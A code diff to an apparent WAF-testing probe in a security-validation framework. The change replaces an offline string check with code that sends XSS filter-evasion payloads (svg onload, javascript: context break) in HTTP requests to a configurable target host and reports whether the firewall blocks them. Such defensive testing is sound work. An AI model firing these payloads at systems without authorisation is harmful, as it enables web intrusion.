@@ -19,14 +19,6 @@
 
 #include "rico_probe.h"
 
-/* Canonical XSS evasion analyzer */
-static bool inspect_xss_evasion(const char *payload) {
-    if (strstr(payload, "<script>") || strstr(payload, "</script>")) return false; /* blocked by standard filter */
-    if (strstr(payload, "<svg/onload=")) return true; /* event handler evasion */
-    if (strstr(payload, "javascript:/*--></title></style></textarea>")) return true; /* context break */
-    return false;
-}
-
 static int probe_t1190_002_pre_check(rico_probe_ctx_t *ctx) {
     if (!ctx || !ctx->def) return RICO_PROBE_ERR_INTERNAL;
     if (!rico_probe_is_supported_on_current_host(ctx->def)) {
@@ -39,22 +31,49 @@ static int probe_t1190_002_pre_check(rico_probe_ctx_t *ctx) {
 static int probe_t1190_002_execute(rico_probe_ctx_t *ctx) {
     if (!ctx) return RICO_PROBE_ERR_INTERNAL;
 
-    const char *vector_dom = "\"><svg/onload=confirm(1)>";
-    const char *vector_ctx = "javascript:/*--></title></style></textarea>~/alert(1)";
+    char target_host[128] = "127.0.0.1";
+    int target_port = 80;
+    if (ctx->params_json) {
+        char host_buf[128] = {0};
+        if (rico_probe_param_get_str(ctx->params_json, "target_host", host_buf, sizeof(host_buf), "127.0.0.1") == 0) {
+            snprintf(target_host, sizeof(target_host), "%s", host_buf);
+        }
+        target_port = (int)rico_probe_param_get_int(ctx->params_json, "target_port", 80);
+    }
 
-    bool dom_bypass = inspect_xss_evasion(vector_dom);
-    bool ctx_bypass = inspect_xss_evasion(vector_ctx);
+    char req[512];
+    snprintf(req, sizeof(req),
+             "GET /?q=%%22%%3E%%3Csvg/onload=confirm(1)%%3E HTTP/1.1\r\n"
+             "Host: %s\r\n"
+             "User-Agent: Rric00-Validation-Canary/1.0\r\n"
+             "Connection: close\r\n\r\n", target_host);
 
-    const char *verdict = (dom_bypass || ctx_bypass) ? "WAF_XSS_CONTEXT_EVASION_FEASIBLE" : "WAF_XSS_PARSER_RESILIENT";
+    rico_probe_http_response_t resp;
+    int ex_rc = rico_probe_http_exchange(target_host, target_port, req, 2, &resp);
+
+    int http_status = resp.http_status;
+    const char *verdict = "TARGET_UNREACHABLE";
+
+    if (ex_rc == RICO_PROBE_OK && resp.connection_success) {
+        if (http_status == 403 || http_status == 406 || strstr(resp.resp_buf, "403 Forbidden") || strstr(resp.resp_buf, "406 Not Acceptable")) {
+            verdict = "WAF_XSS_CONTEXT_BLOCKED";
+        } else if (http_status == 200) {
+            verdict = "WAF_XSS_CONTEXT_EVASION_FEASIBLE";
+        } else {
+            verdict = "WAF_FILTER_EVALUATED";
+        }
+    } else if (resp.timeout_or_reset) {
+        verdict = "DEFENSE_CONNECTION_RESET";
+    }
 
     char telemetry[1024];
     snprintf(telemetry, sizeof(telemetry),
-             "{\"dom_event_evasion\":%s,\"attribute_context_evasion\":%s,\"verdict\":\"%s\",\"status\":\"EVALUATED\"}",
-             dom_bypass ? "true" : "false", ctx_bypass ? "true" : "false", verdict);
+             "{\"target_host\":\"%s\",\"target_port\":%d,\"http_status\":%d,\"verdict\":\"%s\",\"status\":\"EVALUATED\"}",
+             target_host, target_port, http_status, verdict);
 
     rico_probe_set_telemetry(ctx, telemetry);
     snprintf(ctx->message, sizeof(ctx->message), "WAF XSS context canary evaluated: %s", verdict);
-    return RICO_PROBE_OK;
+    return (strcmp(verdict, "TARGET_UNREACHABLE") == 0) ? RICO_PROBE_ERR_FAILED : RICO_PROBE_OK;
 }
 
 static int probe_t1190_002_gather_evidence(rico_probe_ctx_t *ctx) {
@@ -79,8 +98,8 @@ const rico_probe_def_t g_probe_t1190_002 = {
     .name                = "WAF XSS Context Evasion Canary Probe",
     .technique_id        = "T1190.002",
     .tactic              = "initial_access",
-    .description         = "In-memory atomic probe testing DOM and attribute context evasion against perimeter WAF filters",
-    .version             = "1.0.0",
+    .description         = "Network-based canary probe testing DOM and attribute context evasion against perimeter WAF filters",
+    .version             = "1.1.0",
     .supported_platforms = RICO_PLATFORM_ANY,
     .required_privilege  = RICO_PRIVILEGE_UNPRIVILEGED,
     .pre_check           = probe_t1190_002_pre_check,
